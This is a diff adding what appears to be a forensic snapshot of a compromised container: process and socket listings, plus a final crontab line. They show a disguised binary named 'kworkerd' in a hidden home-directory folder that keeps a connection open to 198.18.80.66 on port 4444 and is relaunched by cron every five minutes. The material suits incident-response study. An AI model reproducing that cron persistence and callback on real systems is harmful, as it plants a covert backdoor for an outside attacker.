@@ -1,0 +1,40 @@
+Sun Dec 27 10:15:19 UTC 2026
+USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
+root        3676  0.3  0.0   4328  3732 pts/1    Ss   10:15   0:00 bash
+root        3687  0.0  0.0   6408  3760 pts/1    R+   10:15   0:00  \_ ps auxf
+root           1  0.0  0.0   1108   776 pts/0    Ss   09:45   0:00 /sbin/docker-init -- faro
+root           7  0.0  0.0   2588  1604 pts/0    S+   09:45   0:00 sleep infinity
+root          24  0.0  0.0   4064  1796 pts/0    S+   09:45   0:00  \_ /bin/bash /usr/local/bin/faro
+root          26  0.0  0.0   4064  1752 pts/0    S+   09:45   0:00      \_ /bin/bash /usr/local/bin/faro
+root        3685  0.0  0.0   2588  1680 pts/0    S+   10:15   0:00          \_ sleep 2
+root          33  0.0  0.0 150024  2824 ?        Ssl  09:45   0:00 rsyslogd
+root          38  0.0  0.0  11792  2852 ?        Ss   09:45   0:00 sshd: /usr/sbin/sshd [listener] 0 of 10-100 startups
+root          41  0.0  0.0  14716  2380 ?        Ss   09:45   0:00 nginx: master process nginx
+www-data      42  0.0  0.0  15084  3436 ?        S    09:45   0:00  \_ nginx: worker process
+www-data      43  0.0  0.0  15084  3436 ?        S    09:45   0:00  \_ nginx: worker process
+www-data      44  0.0  0.0  15084  3436 ?        S    09:45   0:00  \_ nginx: worker process
+www-data      45  0.0  0.0  15084  3436 ?        S    09:45   0:00  \_ nginx: worker process
+www-data      46  0.0  0.0  15084  3436 ?        S    09:45   0:00  \_ nginx: worker process
+www-data      47  0.0  0.0  15084  3436 ?        S    09:45   0:00  \_ nginx: worker process
+www-data      49  0.0  0.0  15084  3436 ?        S    09:45   0:00  \_ nginx: worker process
+www-data      50  0.0  0.0  15084  3436 ?        S    09:45   0:00  \_ nginx: worker process
+www-data      51  0.0  0.0  15084  3436 ?        S    09:45   0:00  \_ nginx: worker process
+www-data      52  0.0  0.0  15084  3436 ?        S    09:45   0:00  \_ nginx: worker process
+www-data      53  0.0  0.0  15084  3436 ?        S    09:45   0:00  \_ nginx: worker process
+www-data      54  0.0  0.0  15084  3376 ?        S    09:45   0:00  \_ nginx: worker process
+root          55  0.0  0.0   3864  1660 ?        Ss   09:45   0:00 cron
+Netid State  Recv-Q Send-Q Local Address:Port  Peer Address:PortProcess                                                                                                                                                                                                                                                                                               
+udp   UNCONN 0      0         127.0.0.11:32821      0.0.0.0:*                                                                                                                                                                                                                                                                                                         
+tcp   LISTEN 0      4096      127.0.0.11:42629      0.0.0.0:*                                                                                                                                                                                                                                                                                                         
+tcp   LISTEN 0      128          0.0.0.0:22         0.0.0.0:*    users:(("sshd",pid=38,fd=6))                                                                                                                                                                                                                                                                         
+tcp   LISTEN 0      511          0.0.0.0:80         0.0.0.0:*    users:(("nginx",pid=54,fd=5),("nginx",pid=53,fd=5),("nginx",pid=52,fd=5),("nginx",pid=51,fd=5),("nginx",pid=50,fd=5),("nginx",pid=49,fd=5),("nginx",pid=47,fd=5),("nginx",pid=46,fd=5),("nginx",pid=45,fd=5),("nginx",pid=44,fd=5),("nginx",pid=43,fd=5),("nginx",pid=42,fd=5),("nginx",pid=41,fd=5))
+tcp   LISTEN 0      128             [::]:22            [::]:*    users:(("sshd",pid=38,fd=7))                                                                                                                                                                                                                                                                         
+Netid State  Recv-Q Send-Q Local Address:Port  Peer Address:PortProcess                                                                                                                                                                                                                                                                                               
+udp   UNCONN 0      0         127.0.0.11:32821      0.0.0.0:*                                                                                                                                                                                                                                                                                                         
+tcp   LISTEN 0      4096      127.0.0.11:42629      0.0.0.0:*                                                                                                                                                                                                                                                                                                         
+tcp   LISTEN 0      128          0.0.0.0:22         0.0.0.0:*    users:(("sshd",pid=38,fd=6))                                                                                                                                                                                                                                                                         
+tcp   LISTEN 0      511          0.0.0.0:80         0.0.0.0:*    users:(("nginx",pid=54,fd=5),("nginx",pid=53,fd=5),("nginx",pid=52,fd=5),("nginx",pid=51,fd=5),("nginx",pid=50,fd=5),("nginx",pid=49,fd=5),("nginx",pid=47,fd=5),("nginx",pid=46,fd=5),("nginx",pid=45,fd=5),("nginx",pid=44,fd=5),("nginx",pid=43,fd=5),("nginx",pid=42,fd=5),("nginx",pid=41,fd=5))
+tcp   ESTAB  0      0       198.18.80.10:55746 198.18.80.66:4444 users:(("kworkerd",pid=4148,fd=3))                                                                                                                                                                                                                                                                   
+tcp   LISTEN 0      128             [::]:22            [::]:*    users:(("sshd",pid=38,fd=7))                                                                                                                                                                                                                                                                         
+lrwxrwxrwx 1 profesor profesor 0 Dec 27 10:19 /proc/4148/exe -> /home/profesor/.local/.x/kworkerd
+*/5 * * * * $HOME/.local/.x/kworkerd -d 198.18.80.66 4444 >/dev/null 2>&1
